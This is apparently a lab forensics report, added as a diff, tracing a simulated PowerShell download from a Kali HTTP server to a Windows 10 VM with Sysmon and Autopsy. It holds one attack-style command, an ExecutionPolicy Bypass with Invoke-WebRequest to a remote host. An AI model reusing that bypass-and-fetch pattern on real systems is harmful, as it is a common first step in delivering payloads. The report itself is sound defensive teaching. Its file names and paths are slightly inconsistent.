@@ -1,0 +1,133 @@
+Digital Forensics Investigation Report PowerShell Web Request Artifact
+Investigation
+
+Investigator: Eruvuri Gowtham Reddy
+
+Environment: Virtual Lab using VMware
+
+Systems Used: - Windows 10 Virtual Machine (Victim) - Kali Linux Virtual
+Machine (HTTP Server) - Sysmon for system activity monitoring - Autopsy
+Digital Forensics Platform - Volatility Framework
+
+------------------------------------------------------------------------
+
+1.  Introduction
+
+This investigation was conducted in a controlled virtual lab environment
+to analyze suspicious activity involving a PowerShell command that
+attempted to download content from a remote HTTP server.
+
+The goal of the investigation was to identify system artifacts, analyze
+logs, and reconstruct the sequence of events using digital forensic
+tools.
+
+------------------------------------------------------------------------
+
+2.  Lab Setup
+
+Two virtual machines were used:
+
+Windows 10 VM: This system acted as the victim machine. Sysmon was
+installed to monitor detailed system activity including process creation
+and command execution.
+
+Kali Linux VM: The Kali machine hosted a simple HTTP server using
+Python.
+
+Command used:
+
+python3 -m http.server 8080
+
+This command created a temporary web server on port 8080.
+
+------------------------------------------------------------------------
+
+3.  Attack Simulation
+
+The following PowerShell command was executed on the Windows machine:
+
+powershell -ExecutionPolicy Bypass -Command “Invoke-WebRequest -Uri
+http://192.168.159.128:8080 -OutFile C:2.txt”
+
+This command bypasses PowerShell execution restrictions and sends an
+HTTP request to the Kali server.
+
+The response was saved locally as:
+
+C:2.txt
+
+------------------------------------------------------------------------
+
+4.  Sysmon Log Investigation
+
+Sysmon recorded a Process Creation event indicating that PowerShell was
+executed.
+
+Observed process chain:
+
+cmd.exe -> powershell.exe
+
+The Sysmon logs confirmed that the PowerShell command attempted to
+retrieve data from the remote HTTP server.
+
+------------------------------------------------------------------------
+
+5.  Artifact Discovery
+
+After executing the command, a new file was created:
+
+tempfile2.txt
+
+Location: C:
+
+To verify the integrity of the artifact, a SHA256 hash was calculated.
+
+SHA256: 4c52be58cf7c413bbf2522e7bf4ac7a55972fe3426f70bf4e20d29eef11ed0c3
+
+------------------------------------------------------------------------
+
+6.  Evidence Analysis Using Autopsy
+
+The artifact was imported into the Autopsy Digital Forensics Platform
+for further analysis.
+
+Autopsy was used to: - ingest the evidence - extract strings - perform
+keyword searches - analyze file content
+
+The analysis identified HTML content including:
+
+Directory list
+Directory list
+
+This indicates that the file contained the directory listing generated
+by the Python HTTP server.
+
+------------------------------------------------------------------------
+
+7.  Timeline Reconstruction
+
+The reconstructed timeline of the event is as follows:
+
+1.  Command Prompt opened
+2.  PowerShell executed
+3.  ExecutionPolicy bypass used
+4.  Invoke-WebRequest command executed
+5.  HTTP request sent to Kali server
+6.  Server returned directory listing
+7.  File saved as tempfile2.txt
+8.  Artifact analyzed using Autopsy
+
+------------------------------------------------------------------------
+
+8.  Conclusion
+
+The investigation confirmed that the PowerShell command successfully
+downloaded content from the remote HTTP server and stored it locally on
+the Windows machine.
+
+Sysmon logs, artifact recovery, and forensic analysis tools were used to
+reconstruct the sequence of events and verify the downloaded content.
+
+This investigation demonstrates how PowerShell activity can be analyzed
+using digital forensic techniques to detect suspicious behavior and
+recover relevant evidence.
